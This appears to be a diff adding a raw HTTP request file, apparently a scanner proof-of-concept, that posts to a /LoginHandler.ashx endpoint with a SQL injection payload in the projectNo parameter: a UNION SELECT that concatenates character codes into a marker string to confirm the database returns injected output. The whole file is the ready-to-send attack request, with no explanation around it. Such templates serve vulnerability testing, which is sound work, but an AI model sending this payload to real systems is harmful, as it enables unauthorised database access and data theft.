@@ -1,0 +1,9 @@
+POST /LoginHandler.ashx HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 113
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+Accept-Encoding: gzip
+Connection: close
+
+Method=GetSeller&projectNo=1'union+select+1,concat(char(126),char(126),char(77),char(110),char(126),char(126))--+
